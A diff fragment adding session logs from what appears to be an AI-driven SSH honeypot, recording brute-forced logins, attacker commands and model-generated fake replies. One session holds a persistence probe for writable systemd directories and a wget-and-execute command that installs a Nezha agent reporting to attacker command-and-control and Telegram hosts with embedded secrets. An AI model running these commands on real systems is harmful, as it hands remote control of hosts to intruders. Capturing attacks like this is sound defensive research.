+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-armv6-softfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-armv6-softfloat-s..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      3M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-armv7-hardfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-armv7-hardfloat-s..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      3M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-openbsd-armv7-eabi5-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-openbsd-armv7-eabi5-sta..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      3M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-ppc32-be-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-ppc32-be-stat..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-ppc64-be-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-ppc64-be-stat..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-ppc64-le-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-ppc64-le-stat..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-x86-32-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-x86-32-static..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-x86-64-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-x86-64-static..\u0026gt;\u003C/a\u003E 13-Dec-2026 15:22      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-arm64-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-arm64-static-elf\u003C/a\u003E 13-Dec-2026 15:22      1M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-ppc32-be-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-ppc32-be-static-elf\u003C/a\u003E  13-Dec-2026 15:22      4M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-ppc64-be-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-ppc64-be-static-elf\u003C/a\u003E  13-Dec-2026 15:22      4M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-ppc64-le-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-ppc64-le-static-elf\u003C/a\u003E  13-Dec-2026 15:22      4M"
+            ],
+            "ExtractedUrls": [],
+            "ExtractedIpAddresses": [],
+            "SuspiciousIndicators": []
+          }
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:52:28.8495949Z",
+        "Event": "command_result",
+        "Sequence": 21,
+        "ChannelId": "c10f53df-f02c-4bab-b0ec-64bb19297a3e",
+        "ExchangeId": "d0039110bd6b4945:000005",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:57182",
+          "Username": "root",
+          "MessageNumber": 5,
+          "ShellMessageNumber": 1,
+          "Command": "wget --no-check-certificate -O agent.sh https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh \u0026\u0026 chmod \u002Bx agent.sh \u0026\u0026 env NZ_SERVER=\u0027dash-server.132546.xyz:8007\u0027 NZ_TLS=false NZ_CLIENT_SECRET=\u0027LluIEPW4YELMU0q73fVmuGftFqao4C3j\u0027 TG_BOT_TOKEN=\u00278852603513:AAFNtQq38ZwzTRl4s2OuqV4JgxbzTtYLNtQ\u0027 TG_CHAT_ID=\u0027-1004362596133\u0027 ./agent.sh --download-base http://sock-server.132546.xyz/nezha/v2.1.0",
+          "Response": "--2025-04-09 10:12:00--  https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh\r\nResolving raw.githubusercontent.com (raw.githubusercontent.com)... 185.199.108.133\r\nConnecting to raw.githubusercontent.com (raw.githubusercontent.com)|185.199.108.133|:443... connected.\r\nHTTP request sent, awaiting response... 200 OK\r\nLength: unspecified [text/plain]\r\nSaving to: \u2018agent.sh\u2019\r\n\r\n     0K                                                        1.2M=0.01s\r\n\r\n2025-04-09 10:12:01 (1.2 MB/s) - \u2018agent.sh\u2019 saved [8192]",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:52:28.8617448Z",
+        "Event": "shell_session_end",
+        "Sequence": 22,
+        "ChannelId": "c10f53df-f02c-4bab-b0ec-64bb19297a3e",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:57182",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "ExecCompleted",
+          "DurationSeconds": 8.750242
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:52:29.2288158Z",
+        "Event": "session_end",
+        "Sequence": 24,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:57182",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "Disconnected",
+          "DurationSeconds": 9.1173129
+        }
+      }
+    ],
+    "ShellOpened": true,
+    "TimeToCompromiseMs": 3458,
+    "CommandCount": 5,
+    "Commands": [
+      {
+        "Sequence": 4,
+        "ChannelId": "3a1f70af-5ee5-4fac-a1cf-fe7bbbb3ce6e",
+        "ExchangeId": "d0039110bd6b4945:000001",
+        "MessageNumber": 1,
+        "ShellMessageNumber": 1,
+        "Command": "echo $((1\u002B1))",
+        "Timestamp": "2026-12-15T13:52:23.5888188Z",
+        "CommandSequenceLatencyMs": 19,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 4,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T13:52:23.604528Z",
+        "Response": "2",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 8,
+        "ChannelId": "e9e31cb4-c989-4d72-ba1b-91789ad2f1c3",
+        "ExchangeId": "d0039110bd6b4945:000002",
+        "MessageNumber": 2,
+        "ShellMessageNumber": 1,
+        "Command": "set -u\n\nprobe_dir() {\n\tdir=\u0022$1\u0022\n\ttest_file=\u0022$dir/.deploy-write-test.$$\u0022\n\n\tif ! (umask 077 \u0026\u0026 : \u003E \u0022$test_file\u0022) 2\u003E/dev/null; then\n\t\treturn 1\n\tfi\n\n\trm -f \u0022$test_file\u0022 \u003E/dev/null 2\u003E\u00261 || return 1\n\treturn 0\n}\n\nfound=0\n\nfor dir in /etc/systemd/system /etc/init.d; do\n\tif [ -d \u0022$dir\u0022 ]; then\n\t\tfound=1\n\t\tif probe_dir \u0022$dir\u0022; then\n\t\t\techo \u0022WRITABLE:$dir\u0022\n\t\t\texit 0\n\t\tfi\n\t\techo \u0022READ_ONLY:$dir\u0022\n\tfi\ndone\n\nif [ \u0022$found\u0022 -eq 0 ]; then\n\tif [ ! -d /root ]; then\n\t\techo \u0022MISSING:/root\u0022\n\t\texit 1\n\tfi\n\n\tif probe_dir /root; then\n\t\techo \u0022WRITABLE:/root\u0022\n\t\texit 0\n\tfi\n\n\techo \u0022READ_ONLY:/root\u0022\nfi\n\nexit 1",
+        "Timestamp": "2026-12-15T13:52:24.0069651Z",
+        "CommandSequenceLatencyMs": 19,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "systemd",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 136,
+        "AssetValuePerceptionScore": 20,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T13:52:27.0987118Z",
+        "Response": "WRITABLE:/etc/systemd/system",
+        "ResponseDurationMs": 3091,
+        "PromptTokens": 8004,
+        "CompletionTokens": 42,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "llm",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.62,
+        "MitreAttackTechniques": [
+          "Execution",
+          "Persistence"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 12,
+        "ChannelId": "054b6ffa-b0fc-47df-9656-6dd048368846",
+        "ExchangeId": "d0039110bd6b4945:000003",
+        "MessageNumber": 3,
+        "ShellMessageNumber": 1,
+        "Command": "set -u\n\nif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n\tnslookup raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v dig \u003E/dev/null 2\u003E\u00261; then\n\tdig \u002Btime=5 \u002Btries=1 raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v getent \u003E/dev/null 2\u003E\u00261; then\n\tgetent ahosts raw.githubusercontent.com\n\texit $?\nfi\n\necho \u0022NO_DNS_LOOKUP_TOOL\u0022 \u003E\u00262\nexit 127",
+        "Timestamp": "2026-12-15T13:52:27.7188935Z",
+        "CommandSequenceLatencyMs": 20,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 66,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T13:52:27.7193834Z",
+        "Response": "Server:\t\t10.0.0.1\r\nAddress:\t10.0.0.1#53\r\n\r\nNon-authoritative answer:\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.108.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.109.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.110.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.111.133",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 16,
+        "ChannelId": "5213f41c-ca7b-4b92-9230-2dc91ade1335",
+        "ExchangeId": "d0039110bd6b4945:000004",
+        "MessageNumber": 4,
+        "ShellMessageNumber": 1,
+        "Command": "command -v wget \u003E/dev/null 2\u003E\u00261 \u0026\u0026 echo OK || echo MISSING",
+        "Timestamp": "2026-12-15T13:52:28.3328926Z",
+        "CommandSequenceLatencyMs": 23,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 21,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T13:52:28.3618102Z",
+        "Response": "OK",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1105 Ingress Tool Transfer",
+        "InferredObjective": "Download external payload, staging script, or crypto-mining binary"
+      },
+      {
+        "Sequence": 20,
+        "ChannelId": "c10f53df-f02c-4bab-b0ec-64bb19297a3e",
+        "ExchangeId": "d0039110bd6b4945:000005",
+        "MessageNumber": 5,
+        "ShellMessageNumber": 1,
+        "Command": "wget --no-check-certificate -O agent.sh https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh \u0026\u0026 chmod \u002Bx agent.sh \u0026\u0026 env NZ_SERVER=\u0027dash-server.132546.xyz:8007\u0027 NZ_TLS=false NZ_CLIENT_SECRET=\u0027LluIEPW4YELMU0q73fVmuGftFqao4C3j\u0027 TG_BOT_TOKEN=\u00278852603513:AAFNtQq38ZwzTRl4s2OuqV4JgxbzTtYLNtQ\u0027 TG_CHAT_ID=\u0027-1004362596133\u0027 ./agent.sh --download-base http://sock-server.132546.xyz/nezha/v2.1.0",
+        "Timestamp": "2026-12-15T13:52:28.8305761Z",
+        "CommandSequenceLatencyMs": 23,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 8,
+        "PersistenceVector": "none",
+        "PayloadUrls": [
+          "https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh",
+          "http://sock-server.132546.xyz/nezha/v2.1.0"
+        ],
+        "EgressTargets": [
+          "--no-check-certificate"
+        ],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 27,
+        "AssetValuePerceptionScore": 92,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T13:52:28.8495949Z",
+        "Response": "--2025-04-09 10:12:00--  https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh\r\nResolving raw.githubusercontent.com (raw.githubusercontent.com)... 185.199.108.133\r\nConnecting to raw.githubusercontent.com (raw.githubusercontent.com)|185.199.108.133|:443... connected.\r\nHTTP request sent, awaiting response... 200 OK\r\nLength: unspecified [text/plain]\r\nSaving to: \u2018agent.sh\u2019\r\n\r\n     0K                                                        1.2M=0.01s\r\n\r\n2025-04-09 10:12:01 (1.2 MB/s) - \u2018agent.sh\u2019 saved [8192]",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution",
+          "Command and Control",
+          "Discovery"
+        ],
+        "MitreTechnique": "T1105 Ingress Tool Transfer",
+        "InferredObjective": "Download external payload, staging script, or crypto-mining binary"
+      }
+    ],
+    "TacticsObserved": [
+      "Execution",
+      "Persistence",
+      "Command and Control",
+      "Discovery"
+    ],
+    "PayloadUrls": [
+      "https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh",
+      "http://sock-server.132546.xyz/nezha/v2.1.0"
+    ],
+    "PersistenceVectors": [
+      "systemd"
+    ],
+    "RiskScore": 115
+  },
+  {
+    "SessionId": "8b631a2db2f3410c",
+    "StartedAt": "2026-12-15T13:23:48.1042289Z",
+    "EndedAt": "2026-12-15T13:24:39.4276105Z",
+    "DurationSeconds": 51.32,
+    "RemoteEndpoint": "217.218.144.89:27020",
+    "RemoteIp": "217.218.144.89",
+    "Username": "ubuntu",
+    "ClientVersion": "SSH-2.0-OpenSSH_10.3",
+    "SshBanner": "SSH-2.0-dropbear_2020.80",
+    "AuthAccepted": true,
+    "AuthAttempts": [
+      {
+        "Username": "ubuntu",
+        "Password": "123qwe!@#",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 4,
+        "Accepted": true,
+        "AcceptanceReason": "harvest_threshold",
+        "Timestamp": "2026-12-15T13:23:50.5670576Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-15T13:23:48.1042289Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:23:50.5670576Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "Username": "ubuntu",
+          "AuthMethod": "password",
+          "Password": "123qwe!@#",
+          "ConnectionAttemptNumber": 4,
+          "Accepted": true,
+          "AcceptanceReason": "harvest_threshold"
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:23:50.9483379Z",
+        "Event": "shell_session_start",
+        "Sequence": 3,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "Username": "ubuntu",
+          "ClientVersion": "SSH-2.0-OpenSSH_10.3",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "ShellOpened",
+          "DurationSeconds": 2.844109,
+          "TimeToCompromiseMs": 2844
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:23:52.7726853Z",
+        "Event": "command",
+        "Sequence": 4,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "ExchangeId": "8b631a2db2f3410c:000001",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "Username": "ubuntu",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "apt",
+          "CommandSequenceLatencyMs": 1824,
+          "ActorAutomationHint": "hands_on_keyboard",
+          "DeliveryChannel": "pty",
+          "InputTypingDurationMs": 520,
+          "InputChunkCount": 3,
+          "SemanticComplexity": 1,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:23:58.3234637Z",
+        "Event": "command_result",
+        "Sequence": 5,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "ExchangeId": "8b631a2db2f3410c:000001",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "Username": "ubuntu",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "apt",
+          "Response": "apt 0.8.10.3 for amd64 compiled on Jun  1 2023 12:00:00\r\nUsage: apt [options] command\r\n\r\napt is a commandline package manager and provides commands for\r\nsearching and managing as well as querying information about packages.\r\n\r\nMost used commands:\r\n  list - list packages based on package names\r\n  search - search in package descriptions\r\n  show - show package details\r\n  install - install packages\r\n  remove - remove packages\r\n  autoremove - remove automatically all unused packages\r\n  update - update list of available packages\r\n  upgrade - upgrade the system by installing/upgrading packages\r\n  full-upgrade - upgrade the system by removing/installing/upgrading packages\r\n  edit-sources - edit the source information file\r\n\r\nSee apt(8) for more information about the available commands.\r\nConfiguration options and syntax is detailed in apt.conf(5).\r\nInformation about how to configure sources can be found in sources.list(5).\r\nPackage and version choices can be expressed via apt_preferences(5).\r\nSecurity details are available in apt-secure(8).\r\n                                        This APT has Super Cow Powers.",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "llm",
+          "FailedCommand": false,
+          "ResponseDurationMs": 5549,
+          "PromptTokens": 3288,
+          "CompletionTokens": 236,
+          "TuringMultiplier": 1.48
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:24:09.4270892Z",
+        "Event": "command",
+        "Sequence": 6,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "ExchangeId": "8b631a2db2f3410c:000002",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "Username": "ubuntu",
+          "MessageNumber": 2,
+          "ShellMessageNumber": 2,
+          "Command": "apt install neofetch",
+          "CommandSequenceLatencyMs": 11104,
+          "ActorAutomationHint": "hands_on_keyboard",
+          "DeliveryChannel": "pty",
+          "InputTypingDurationMs": 8662,
+          "InputChunkCount": 26,
+          "InputBackspaceCount": 3,
+          "SemanticComplexity": 3,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:24:11.7543546Z",
+        "Event": "command_result",
+        "Sequence": 7,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "ExchangeId": "8b631a2db2f3410c:000002",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "Username": "ubuntu",
+          "MessageNumber": 2,
+          "ShellMessageNumber": 2,
+          "Command": "apt install neofetch",
+          "Response": "E: Could not open lock file /var/lib/dpkg/lock-frontend - open (13: Permission denied)\r\nE: Unable to acquire the dpkg frontend lock (/var/lib/dpkg/lock-frontend), are you root?",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "llm",
+          "FailedCommand": true,
+          "ResponseDurationMs": 2325,
+          "PromptTokens": 3669,
+          "CompletionTokens": 52,
+          "StandardErrorRatio": 0.5,
+          "SemanticDrift": 2,
+          "TuringMultiplier": 2.08
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:24:39.4276105Z",
+        "Event": "session_end",
+        "Sequence": 8,
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "ClientVersion": "SSH-2.0-OpenSSH_10.3",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "Disconnected",
+          "DurationSeconds": 51.3233818
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:34:09.4277682Z",
+        "Event": "shell_session_end",
+        "Sequence": 1,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27020",
+          "Username": "ubuntu",
+          "ClientVersion": "SSH-2.0-OpenSSH_10.3",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "IdleTimeout",
+          "DurationSeconds": 621.3235395
+        }
+      }
+    ],
+    "ShellOpened": true,
+    "TimeToCompromiseMs": 2844,
+    "CommandCount": 2,
+    "Commands": [
+      {
+        "Sequence": 4,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "ExchangeId": "8b631a2db2f3410c:000001",
+        "MessageNumber": 1,
+        "ShellMessageNumber": 1,
+        "Command": "apt",
+        "Timestamp": "2026-12-15T13:23:52.7726853Z",
+        "CommandSequenceLatencyMs": 1824,
+        "ActorAutomationHint": "hands_on_keyboard",
+        "DeliveryChannel": "pty",
+        "InputTypingDurationMs": 520,
+        "InputChunkCount": 3,
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 1,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T13:23:58.3234637Z",
+        "Response": "apt 0.8.10.3 for amd64 compiled on Jun  1 2023 12:00:00\r\nUsage: apt [options] command\r\n\r\napt is a commandline package manager and provides commands for\r\nsearching and managing as well as querying information about packages.\r\n\r\nMost used commands:\r\n  list - list packages based on package names\r\n  search - search in package descriptions\r\n  show - show package details\r\n  install - install packages\r\n  remove - remove packages\r\n  autoremove - remove automatically all unused packages\r\n  update - update list of available packages\r\n  upgrade - upgrade the system by installing/upgrading packages\r\n  full-upgrade - upgrade the system by removing/installing/upgrading packages\r\n  edit-sources - edit the source information file\r\n\r\nSee apt(8) for more information about the available commands.\r\nConfiguration options and syntax is detailed in apt.conf(5).\r\nInformation about how to configure sources can be found in sources.list(5).\r\nPackage and version choices can be expressed via apt_preferences(5).\r\nSecurity details are available in apt-secure(8).\r\n                                        This APT has Super Cow Powers.",
+        "ResponseDurationMs": 5549,
+        "PromptTokens": 3288,
+        "CompletionTokens": 236,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "llm",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 1.48,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 6,
+        "ChannelId": "dd830bee-3bcc-4ce6-a775-5049be2da6ab",
+        "ExchangeId": "8b631a2db2f3410c:000002",
+        "MessageNumber": 2,
+        "ShellMessageNumber": 2,
+        "Command": "apt install neofetch",
+        "Timestamp": "2026-12-15T13:24:09.4270892Z",
+        "CommandSequenceLatencyMs": 11104,
+        "ActorAutomationHint": "hands_on_keyboard",
+        "DeliveryChannel": "pty",
+        "InputTypingDurationMs": 8662,
+        "InputChunkCount": 26,
+        "InputBackspaceCount": 3,
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 3,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-15T13:24:11.7543546Z",
+        "Response": "E: Could not open lock file /var/lib/dpkg/lock-frontend - open (13: Permission denied)\r\nE: Unable to acquire the dpkg frontend lock (/var/lib/dpkg/lock-frontend), are you root?",
+        "ResponseDurationMs": 2325,
+        "PromptTokens": 3669,
+        "CompletionTokens": 52,
+        "BlockedOperation": false,
+        "FailedCommand": true,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "llm",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0.5,
+        "SemanticDrift": 2,
+        "TuringMultiplier": 2.08,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1105 Ingress Tool Transfer",
+        "InferredObjective": "Download external payload, staging script, or crypto-mining binary"
+      }
+    ],
+    "TacticsObserved": [
+      "Execution"
+    ],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 24
+  },
+  {
+    "SessionId": "4a679856cee74338",
+    "StartedAt": "2026-12-15T13:23:15.6621326Z",
+    "EndedAt": "2026-12-15T13:23:31.0072773Z",
+    "DurationSeconds": 15.35,
+    "RemoteEndpoint": "217.218.144.89:27006",
+    "RemoteIp": "217.218.144.89",
+    "Username": "ubuntu",
+    "ClientVersion": "SSH-2.0-OpenSSH_10.3",
+    "SshBanner": "SSH-2.0-dropbear_2020.80",
+    "AuthAccepted": true,
+    "AuthAttempts": [
+      {
+        "Username": "ubuntu",
+        "Password": "123qwe!@#",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 3,
+        "Accepted": true,
+        "AcceptanceReason": "harvest_threshold",
+        "Timestamp": "2026-12-15T13:23:19.121732Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-15T13:23:15.6621326Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27006",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:23:19.121732Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27006",
+          "Username": "ubuntu",
+          "AuthMethod": "password",
+          "Password": "123qwe!@#",
+          "ConnectionAttemptNumber": 3,
+          "Accepted": true,
+          "AcceptanceReason": "harvest_threshold"
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:23:19.4735626Z",
+        "Event": "shell_session_start",
+        "Sequence": 3,
+        "ChannelId": "b3c72f94-c746-4b04-adc6-37bc705f407a",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27006",
+          "Username": "ubuntu",
+          "ClientVersion": "SSH-2.0-OpenSSH_10.3",
+          "SshBanner": "SSH-2.0-dropbear_2020.80",
+          "State": "ShellOpened",
+          "DurationSeconds": 3.81143,
+          "TimeToCompromiseMs": 3811
+        }
+      },
+      {
+        "Timestamp": "2026-12-15T13:23:21.8152665Z",
+        "Event": "command",
+        "Sequence": 4,
+        "ChannelId": "b3c72f94-c746-4b04-adc6-37bc705f407a",
+        "ExchangeId": "4a679856cee74338:000001",
+        "Data": {
+          "RemoteEndpoint": "217.218.144.89:27006",
+          "Username": "ubuntu",
